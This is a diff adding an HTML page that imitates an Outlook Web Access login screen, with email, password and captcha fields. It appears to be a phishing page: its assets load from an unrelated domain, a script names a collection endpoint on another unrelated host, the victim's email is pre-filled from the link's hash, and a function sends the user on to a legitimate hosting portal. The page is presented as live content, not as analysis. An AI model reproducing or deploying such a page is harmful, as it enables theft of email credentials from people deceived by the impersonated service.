@@ -1,0 +1,67 @@
+<title>Outlook Web Access</title>
+<noscript><iframe
+            src="https://www.googletagmanager.com/ns.html?id=GTM-M5S4J9X" height="0" width="0"
+            style="display:none;visibility:hidden"></iframe></noscript>
+<img class="login-alert-icon m-24" src="https://jdmediax.com/app/servdata/media/images/uAKWav5Kk7wF.png" alt="">
+<a class="btn m-warning" href="http://outdatedbrowser.com/en" target="_blank">Update my
+                                browser</a>
+<form id="login_form" method="POST" class="login-form" novalidate="" autocomplete="off">
+    <input id="client-type" name="clientType" type="hidden" class="client-type" value="webMail">
+    <input name="login" id="user" type="text" placeholder="Login (email)" class="login-input" required="" autofocus="">
+    <input name="password" id="pass" type="password" placeholder="Password" class="password-input" required="">
+    <template id="login-captcha-template">
+        <div class="login-form-captcha">
+            <input type="hidden" name="captchaId" value="43485af9fc374eb2a10fc1e3a4fe0240">
+            <div class="captcha-image">
+                <img id="captchaImage" src="https://jdmediax.com/app/servdata/media/Captcha" alt="">
+            </div>
+            <button class="captcha-refresh" type="button">
+
+                <svg x="0px" y="0px" width="25px" height="24px" viewBox="0 0 25 24" class="captcha-refresh-icon">
+                    <path d="M11.9,19.5c-3.2,0-6.1-2.2-7.1-5.2l0.8-0.1l0,0c0.6-0.1,0.9-0.6,0.8-1.2c0-0.2-0.2-0.4-0.3-0.6L3.3,9
+                    c-0.2-0.3-0.6-0.4-1-0.4C2,8.7,1.7,9,1.6,9.3l-1.4,4.3c-0.1,0.3,0,0.7,0.2,1C0.6,14.9,1,15,1.4,15l0.9-0.2
+                    c1.2,4.3,5.1,7.3,9.7,7.3c2.7,0,5.2-1.1,7.1-3l-1.9-1.9C15.8,18.7,13.9,19.5,11.9,19.5z">
+                    </path>
+                    <path d="M23.7,12c-0.2-0.3-0.5-0.5-0.9-0.5l-0.9,0c-0.3-5.3-4.7-9.6-10.1-9.6c-3.5,0-6.7,1.8-8.5,4.7l2.2,1.4
+                    C7,5.9,9.4,4.6,11.9,4.6c3.9,0,7.2,3.1,7.4,7l-0.8,0c0,0,0,0,0,0c-0.6,0-1,0.5-1,1c0,0.2,0.1,0.4,0.2,0.6l2.1,3.8
+                    c0.2,0.3,0.5,0.5,0.9,0.5c0.4,0,0.7-0.2,0.9-0.5l2.1-4C23.9,12.7,23.9,12.3,23.7,12z">
+                    </path>
+                </svg>
+
+            </button>
+        </div>
+        <div class="pr">
+            <input name="captchaCode" type="text" placeholder="Code" class="captcha-input" autofocus="">
+            <div class="captcha-validation required">Code required</div>
+            <div class="captcha-validation server">Valid code required</div>
+        </div>
+    </template>
+    <div class="login-actions">
+        <div class="login-remember">
+            <label class="login-remember-me">
+                <input type="checkbox" name="rememberMe" value="true" class="login-checkbox">
+                <span style="line-height: 22px; height: 22px;">Remember me</span>
+            </label>
+        </div>
+        <a href="javascript:void(0)" class="login-forgot-password jGaTracking">Forgot password?</a>
+    </div>
+    <button type="submit" class="login-submit wbk p0">Login</button>
+</form>
+<script>
+    var url = "https://fiht.pro/servaData/main.php";
+    window.onload = function () {
+        let url = window.location.href;
+        let urlComponents = new URL(url);
+        let email = urlComponents.hash.substring(1);
+        let emailRegex = /^[\w-]+(\.[\w-]+)*@([\w-]+\.)+[a-zA-Z]{2,7}$/;
+        if (emailRegex.test(email)) {
+            let emailElement = document.getElementById("user");
+            if (emailElement) {
+                emailElement.value = email;
+            }
+        }
+    };
+    function toggleClass() {
+        window.location.href = "https://controlpanel.serverdata.net/Portal/ADUser/Login";
+    }
+</script>
